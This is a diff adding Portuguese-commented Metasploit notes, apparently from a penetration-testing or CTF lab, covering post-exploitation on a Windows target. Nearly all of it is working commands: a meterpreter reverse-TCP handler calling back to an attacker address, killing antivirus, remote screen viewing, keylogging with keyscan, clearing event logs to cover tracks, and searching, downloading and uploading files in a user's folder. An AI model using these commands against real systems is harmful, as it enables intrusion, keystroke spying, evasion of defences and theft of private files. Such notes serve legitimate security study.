@@ -114,3 +114,37 @@ exploit  # comando para rodar o exploit que vai realizar o ataque, se aparecer S
 sessions 3 #interage com a sessão 3 use comandos como getuid, getsystem para obter informações
 getuid # se aparecer NT AUTHORITY\SYSTEM significa que foi alterado o privilégio para admin
 whoami /priv  # saber os privilégios que o usuário atual tem 
+
+
+# Extração de dados com Metasploit
+
+msfconsole
+use multi/handler
+set payload windows/meterpreter/reverse_tcp 
+set LHOST 192.168.0.107
+set Lport 4444
+run
+# após o estabelecimento da sessão (TCP handler on) faça o procedimentos a seguir 
+run killav    #para o antivirus do alvo ou.   run post/windows/manage/killav  # se aparecer
+# a mensagem de No target processes were found, significa que não há antivirus
+run vnc   # estalece outra sessão com o host remoto mostrando a tela do alvo atacado mas sem interagir
+screenshare   # estalece outra sessão com o host remoto mostrando a tela do alvo atacado mas sem interagir
+# porem pelo navegador para sair use ctrl c.
+keyscan_start   # esse comando usa um sniffer para capturar tudo que for digitado no host alvo
+keyscan_dump  # mostra o que foi digitado no host alvo
+keyscan_stop  # para o sniffer
+clearev  # limpar os log, apresentar falha será necessário refazer o procedimento de escalonamento
+
+# Pegando o arquivo do host alvo
+sessions 1   # estabelece conexão com a sessão 1
+search -d C:/Users -f *.txt   #faz uma busca dos arquivos .txt na pasta Users do alvo
+download -h # mostra os paremetros de uso para baixar arquivos
+download C:/Users/Maria/Documents/flag.txt   # será feito o download do arquivo flag.txt da usária maria
+# para a pasta home/kali, para validar de ls ou vá no kali na pasta home para vê o arquivo baixado
+
+#Enviando arquivo paro o host alvo
+sessions 1 #estabelece conexão com a sessão 1
+upload -h  # mostra os parametros para enviar os arquivos
+upload ./teste.txt C:/users/Maria/Documents   #envia para o arquivo teste.txt para a pasta Documents da
+#Usuária Maria caso você não estiver no diretório do arquivo passe o caminho de origem ou entre nele
+# valide na pasta Documents do host alvo 
